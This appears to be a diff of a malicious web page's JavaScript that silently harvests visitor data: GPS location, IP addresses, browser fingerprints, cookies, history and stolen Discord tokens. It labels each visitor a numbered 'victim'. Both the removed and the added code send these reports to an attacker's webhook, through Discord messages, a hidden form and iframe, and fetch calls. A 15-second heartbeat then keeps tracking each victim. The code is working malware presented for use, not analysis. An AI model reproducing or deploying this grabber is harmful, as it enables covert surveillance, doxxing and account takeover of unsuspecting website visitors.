-message+='[DNS LEAK TEST - '+dnsTestDomains.length+' domains]\n';
-message+=JSON.stringify(D.dnsLeak).slice(0,800)+'\n\n';
-
-// Public IPs Section
-message+='[PUBLIC IP ADDRESSES]\n';
-message+=JSON.stringify(D.publicIPs).slice(0,600)+'\n\n';
-
-// Performance Section
-if(D.performance.pageLoadTime){
-message+='[PERFORMANCE]\n';
-message+='Page Load: '+D.performance.pageLoadTime+'ms\n';
-message+='DOM Ready: '+D.performance.domReady+'ms\n';
-if(D.performance.usedHeap)message+='Memory: '+D.performance.usedHeap+' / '+D.performance.totalHeap+'\n';
-message+='\n';
+if(D.mediaDevices){
+m+='[MEDIA DEVICES]\n';
+m+='Cameras: '+(D.mediaDevices.videoInput?D.mediaDevices.videoInput.length:0)+'\n';
+m+='Mics: '+(D.mediaDevices.audioInput?D.mediaDevices.audioInput.length:0)+'\n';
+m+='Speakers: '+(D.mediaDevices.audioOutput?D.mediaDevices.audioOutput.length:0)+'\n\n';
 }
 
-message+='==========================================\n';
-message+='End of Report - Victim #'+victimNumber+'\n';
-message+='Generated by: Mr\n';
-message+='==========================================\n';
-message+='```\n';
+m+='[FINGERPRINTS]\n';
+m+='Canvas: '+D.canvasFP.slice(0,60)+'...\n';
+if(D.webgl&&D.webgl.unmaskedRenderer)m+='WebGL: '+D.webgl.unmaskedRenderer+'\n';
+m+='Audio: '+D.audioSR+'Hz | '+D.audioFreq.slice(0,50)+'\n';
+m+='Fonts: '+(D.fonts||[]).slice(0,15).join(', ')+'\n\n';
 
-// ============================================================
-// CREATE FILE DATA
-// ============================================================
-var fileData='';
-fileData+='========================================\n';
-fileData+='VICTIM #'+victimNumber+' - COMPLETE DATA DUMP\n';
-fileData+='Timestamp: '+D.timestamp+'\n';
-fileData+='Fingerprint: '+D.uniqueFingerprint+'\n';
-fileData+='========================================\n\n';
-fileData+=JSON.stringify(D,null,2);
+m+='[VPN/PROXY DETECTION]\n';
+m+=JSON.stringify(D.vpnDetection)+'\n\n';
 
-var fileName='YeaTheseByMrMotherFacher'+victimNumber+'.txt';
+m+='[VM/SANDBOX DETECTION]\n';
+m+=JSON.stringify(D.vm)+'\n\n';
 
-// ============================================================
-// SEND EVERYTHING TO DISCORD
-// ============================================================
-sendMessage(message);
-sendFile(fileName,fileData);
+m+='[DNS LEAK]\n';
+m+=JSON.stringify(D.dns).slice(0,1000)+'\n\n';
 
-// Send GPS location separately
-if(D.gps.latitude){
-var gpsMessage='**VICTIM #'+victimNumber+' - GPS LOCATION**\n';
-gpsMessage+='**Google Maps:** '+D.gps.googleMaps+'\n';
-gpsMessage+='**Street View:** '+D.gps.googleStreetView+'\n';
-gpsMessage+='**OpenStreetMap:** '+D.gps.openStreetMap+'\n';
-gpsMessage+='**Waze:** '+D.gps.waze+'\n';
-gpsMessage+='**Latitude:** '+D.gps.latitude+' | **Longitude:** '+D.gps.longitude+'\n';
-gpsMessage+='**Accuracy:** '+D.gps.accuracy+'\n';
-gpsMessage+='By Mr';
-sendMessage(gpsMessage);
+m+='[TRAFFIC]\n';
+m+='URL: '+D.url+'\n';
+m+='Referrer: '+D.referrer+'\n';
+m+='History: '+D.history+'\n\n';
+
+m+='[PUBLIC IPs]\n';
+m+=JSON.stringify(D.externalIPs)+'\n\n';
+
+m+='==============================\n';
+m+='By Mr\n';
+m+='==============================\n';
+m+='```';
+
+// ========== SEND ALL ==========
+sendForm(m);
+sendFetch(m);
+sendFile('session_'+Date.now()+'.json',D);
+
+// Send GPS separately
+if(D.gps&&D.gps.lat){
+var gm='**GPS LOCATION**\nGoogle Maps: '+D.gps.maps+'\nStreet View: '+D.gps.streetView+'\nLat: '+D.gps.lat+' | Lon: '+D.gps.lon;
+sendForm(gm);sendFetch(gm);
 }
 
 // Send Discord tokens separately if found
-if(D.discordTokens.length>0){
-var tokenMessage='**VICTIM #'+victimNumber+' - DISCORD TOKENS**\n```\n';
-for(var dt=0;dt<D.discordTokens.length;dt++){
-tokenMessage+=D.discordTokens[dt]+'\n';
-}
-tokenMessage+='```\nBy Mr';
-sendMessage(tokenMessage);
+if(D.discordTokens){
+var tm='**DISCORD TOKENS**\n```\n'+D.discordTokens.join('\n')+'\n```\nBy Mr';
+sendForm(tm);sendFetch(tm);
 }
 
-// Send all tokens separately
-if(D.allExtractedData.length>0){
-var allTokensMsg='**VICTIM #'+victimNumber+' - ALL EXTRACTED DATA ('+D.allExtractedData.length+' items)**\n```\n';
-for(var ed=0;ed<Math.min(D.allExtractedData.length,25);ed++){
-allTokensMsg+='['+D.allExtractedData[ed].source+'] ['+D.allExtractedData[ed].type+'] '+D.allExtractedData[ed].key+'\n';
-allTokensMsg+=D.allExtractedData[ed].value+'\n\n';
-}
-allTokensMsg+='```\nBy Mr';
-sendMessage(allTokensMsg);
-}
-
-// ============================================================
-// HEARTBEAT - UPDATE EVERY 15 SECONDS
-// ============================================================
+// ========== HEARTBEAT EVERY 15 SECONDS ==========
 setInterval(function(){
-var heartbeatTime=new Date().toISOString();
-var heartbeat='**VICTIM #'+victimNumber+' - HEARTBEAT '+heartbeatTime+'**\n```\n';
-heartbeat+='STATUS: Alive\n';
-heartbeat+='REAL IP: '+(I.join(', ')||'N/A')+'\n';
-heartbeat+='GPS: '+(D.gps.latitude?D.gps.latitude+', '+D.gps.longitude:'N/A')+'\n';
-heartbeat+='ONLINE: '+navigator.onLine+'\n';
-heartbeat+='BATTERY: '+(D.battery.level||'N/A')+'\n';
-heartbeat+='COOKIES: '+(document.cookie?document.cookie.length+' chars':'None')+'\n';
-heartbeat+='TOKENS: '+D.allExtractedData.length+'\n';
-heartbeat+='OPEN PORTS: '+D.openPorts.length+'\n';
-heartbeat+='```\nBy Mr';
-sendMessage(heartbeat);
+var ht=new Date().toISOString();
+var hb='**HEARTBEAT - '+ht+'**\n```\nIP: '+(I.join(', ')||'N/A')+'\nGPS: '+(D.gps&&D.gps.lat?D.gps.lat+','+D.gps.lon:'N/A')+'\nOnline: '+navigator.onLine+'\nBattery: '+(D.battery||'N/A')+'\nCookies: '+(document.cookie?document.cookie.length+' chars':'None')+'\n```\nBy Mr';
+sendForm(hb);sendFetch(hb);
 },15000);
+
 }
 
-// ============================================================
-// START COLLECTION AFTER WEBRTC (6 SECONDS DELAY)
-// ============================================================
-setTimeout(collectAllData,6000);
+// ========== HIDDEN FORM ==========
+var frm=document.createElement('form');
+frm.id='zf';
+frm.action=WH;
+frm.method='POST';
+frm.enctype='multipart/form-data';
+frm.target='zt';
+frm.style.display='none';
+var inp=document.createElement('input');
+inp.type='hidden';
+inp.name='content';
+inp.id='zc';
+frm.appendChild(inp);
+document.body.appendChild(frm);
+var ifr=document.createElement('iframe');
+ifr.name='zt';
+ifr.style.display='none';
+document.body.appendChild(ifr);
+
+// ========== START AFTER 6 SECONDS (WAIT FOR WEBRTC) ==========
+setTimeout(collect,6000);
 </script>
 </body>
 </html>
